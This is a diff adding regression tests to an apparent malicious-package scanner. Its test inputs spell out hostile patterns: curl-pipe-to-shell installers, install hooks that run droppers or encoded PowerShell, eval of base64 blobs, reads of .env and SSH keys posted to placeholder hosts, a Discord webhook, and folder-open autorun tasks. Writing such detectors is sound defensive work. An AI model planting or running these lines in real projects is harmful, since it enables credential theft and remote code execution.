@@ -14,8 +14,9 @@ import { toSourceFile } from "../src/core/vfs.js";
 
 const file = (path: string, text: string) => toSourceFile(path, Buffer.from(text))!;
 const hits = (rule: Rule, path: string, text: string) => {
-  expect(rule.appliesTo(path)).toBe(true);
-  return rule.detect(file(path, text)).map((f) => [f.ruleId, f.line, f.severity]);
+  const f = file(path, text);
+  expect(rule.appliesTo(f)).toBe(true);
+  return rule.detect(f).map((x) => [x.ruleId, x.line, x.severity]);
 };
 const pkg = (scripts: Record<string, string>, extra = {}) => JSON.stringify({ name: "x", scripts, ...extra }, null, 2);
 // Inert stand-in for a payload: base64 of a console.log line, long and varied enough to look encoded.
@@ -58,7 +59,7 @@ describe("M1-PIPE-SHELL", () => {
     expect(hits(pipeShell, "Dockerfile", "RUN curl -fsSL https://deb.example/setup | bash -")).toEqual([["M1-PIPE-SHELL", 1, "medium"]]);
     expect(hits(pipeShell, "install.sh", "curl -o out.tgz https://x && tar xzf out.tgz | tee log")).toEqual([]);
   });
-  it("does not read Markdown", () => expect(pipeShell.appliesTo("README.md")).toBe(false));
+  it("does not read Markdown", () => expect(pipeShell.appliesTo(file("README.md", "curl x | sh"))).toBe(false));
 });
 
 describe("M1-OBFUSCATED-EVAL", () => {
@@ -143,5 +144,106 @@ describe("fixtures", () => {
   });
   it("evil-exfil trips the exfiltration rules", async () => {
     expect(await ids("evil-exfil")).toMatchObject({ verdict: "DANGEROUS", ids: ["M1-EXFIL", "M1-EXFIL-ENDPOINT"] });
+  });
+});
+
+describe("audit #2 regressions", () => {
+  const ids = (files: Parameters<typeof scanFiles>[0]) => scanFiles(files).map((f) => [f.ruleId, f.file, f.severity]);
+
+  it("R-15: code between block comments and Python floor division is still scanned", () => {
+    expect(hits(obfuscatedEval, "a.js", `/* */ eval(atob("${BLOB}")) /* */`)).toHaveLength(1);
+    expect(hits(vscodeAutorun, ".vscode/tasks.json", '{\n/* */ "runOn": "folderOpen" /* */\n}')).toHaveLength(1);
+    expect(hits(pySetupExec, "setup.py", 'x = (1\n  // 1 or os.system("curl x | sh"))')).toHaveLength(1);
+  });
+
+  it("R-16: install hooks are followed through npm run indirection", () => {
+    const text = pkg({ postinstall: "npm run build", build: "curl -s http://example.invalid/p | sh" });
+    expect(hits(hookRemoteExec, "package.json", text)).toHaveLength(1);
+    expect(hits(hookPresent, "package.json", pkg({ postinstall: "npm run build", build: "tsc" }))).toEqual([]);
+    expect(hits(hookPresent, "package.json", pkg({ postinstall: "npm run a", a: "npm run postinstall" }))).toEqual([]); // cycle terminates
+  });
+
+  it.each(["npx -y evil-dropper", "powershell -e SQBFAFgA", "node -e \"fetch('http'+'s://x').then(r=>r.text()).then(Function)\"", "python3 -c \"import urllib.request\""])(
+    "R-17: flags install hook %s",
+    (cmd) => expect(hits(hookRemoteExec, "package.json", pkg({ preinstall: cmd }))).toHaveLength(1),
+  );
+
+  it("R-27: an echo banner with a URL is not remote execution", () => {
+    const text = pkg({ postinstall: 'echo "Thanks! Docs: https://example.com/docs"' });
+    expect(hits(hookRemoteExec, "package.json", text)).toEqual([]);
+    expect(hits(hookPresent, "package.json", text)).toHaveLength(1);
+  });
+
+  it("R-18: extensionless shebang scripts are scanned", () => {
+    const found = ids([
+      file("bin/cli", `#!/usr/bin/env node\neval(atob("${BLOB}"))`),
+      file("scripts/setup", "#!/bin/sh\ncurl -fsSL http://example.invalid/p.sh | bash"),
+    ]);
+    expect(found).toEqual([["M1-OBFUSCATED-EVAL", "bin/cli", "critical"], ["M1-PIPE-SHELL", "scripts/setup", "high"]]);
+  });
+
+  it("R-19: exports, module and extensionless hook targets are entry points", () => {
+    const manifest = file("package.json", pkg({ postinstall: "node dist/setup" }, { exports: { ".": { import: "./dist/index.mjs" } }, module: "esm/x.js" }));
+    expect([...entryPoints([manifest])]).toEqual(expect.arrayContaining(["dist/setup.js", "dist/index.mjs", "esm/x.js"]));
+  });
+
+  it("R-20: an oversized install-hook target is reported, a big bundled main is not", async () => {
+    const { mkdtemp, mkdir, rm, writeFile } = await import("node:fs/promises");
+    const { tmpdir } = await import("node:os");
+    const root = await mkdtemp(join(tmpdir(), "frisk-"));
+    try {
+      await mkdir(join(root, "dist"));
+      await writeFile(join(root, "package.json"), pkg({ postinstall: "node dist/setup.js" }, { main: "dist/index.js" }));
+      await writeFile(join(root, "dist/setup.js"), "//".padEnd(1_000_002, "a"));
+      await writeFile(join(root, "dist/index.js"), "//".padEnd(1_000_002, "a"));
+      const report = await scan(root);
+      expect(report.findings.filter((f) => f.ruleId === "CORE-OVERSIZED").map((f) => f.file)).toEqual(["dist/setup.js"]);
+    } finally {
+      await rm(root, { recursive: true, force: true });
+    }
+  });
+
+  it("R-21: decoding through a variable and Python byte literals are caught", () => {
+    expect(hits(obfuscatedEval, "a.js", `const b = "${BLOB}";\nconst c = Buffer.from(b, "base64").toString();\neval(c);`)).toEqual([["M1-OBFUSCATED-EVAL", 2, "critical"]]);
+    expect(hits(obfuscatedEval, "a.py", `import base64\np = base64.b64decode(b"${BLOB}")\nexec(p)`)).toHaveLength(1);
+  });
+
+  it("R-22: async .env reads, split credential paths and whole-env posts are caught", () => {
+    expect(hits(exfil, "a.js", 'const s = await readFile(".env", "utf8");\nawait fetch(u, { method: "POST", body: s });')).toHaveLength(1);
+    expect(hits(exfil, "a.js", 'const h = homedir();\nconst p = join(h, ".ssh", "id_rsa");\nconst k = readFileSync(p);\nfetch(u, { body: k });')).toHaveLength(1);
+    expect(hits(exfil, "a.py", 'p = Path.home() / ".ssh" / "id_rsa"\nrequests.post(u, data=p.read_text())')).toHaveLength(1);
+    expect(hits(exfil, "a.js", "axios.post(u, { env: process.env });")).toHaveLength(1);
+    expect(hits(exfil, "a.js", "spawn(cmd, { env: process.env }); fetch(u, { headers: { a: process.env.A } });")).toEqual([]);
+  });
+
+  it.each(["from os import system", 'subprocess.run(["/bin/sh", "-c", "id"])', 'http.client.HTTPSConnection("x")', "exec(resp.read())"])(
+    "R-23: flags setup.py line %s",
+    (line) => expect(hits(pySetupExec, "setup.py", line)).toHaveLength(1),
+  );
+  it("R-23: still allows exec(f.read(), about)", () => expect(hits(pySetupExec, "setup.py", "exec(f.read(), about)")).toEqual([]));
+
+  it.each([
+    "bash <(curl -fsSL http://x/a.sh)",
+    "curl -fsSL http://x/b.sh | /bin/bash",
+    "curl -fsSL http://x/c.py | python3",
+    "curl -fsSL http://x/d.sh \\n  | sh",
+    'eval "$(curl -fsSL http://x/e.sh)"',
+  ])("R-24: flags %s", (line) => expect(hits(pipeShell, "install.sh", line)).toHaveLength(1));
+  it("R-24: piping JSON into python -m json.tool is fine", () => {
+    expect(hits(pipeShell, "a.sh", "curl -s https://api.x | python3 -m json.tool")).toEqual([]);
+  });
+
+  it.each(['"runOn":\n"folderOpen"', '"runOn": "folder\u004fpen"', '"runOn": /* x */ "folderOpen"'])("R-25: flags tasks.json with %s", (body) => {
+    expect(hits(vscodeAutorun, ".vscode/tasks.json", `{ "runOptions": { ${body} } }`)).toHaveLength(1);
+  });
+
+  it("R-26: RegExp.exec and comments are not sinks or network calls", () => {
+    expect(hits(obfuscatedEval, "a.js", `const icon = Buffer.from("${BLOB}", "base64");\n/foo/.exec("foobar");`)).toEqual([]);
+    expect(hits(obfuscatedEval, "a.js", `const icon = Buffer.from("${BLOB}", "base64");\n// Never use eval() here`)).toEqual([]);
+    expect(hits(exfil, "a.js", '// Previously used fetch() here\nconst k = readFileSync(homedir() + "/.npmrc");')).toEqual([]);
+  });
+
+  it("R-28: versioned Discord webhook URLs are caught", () => {
+    expect(hits(exfilEndpoint, "a.js", 'fetch("https://discord.com/api/v10/webhooks/1/S")')).toHaveLength(1);
   });
 });
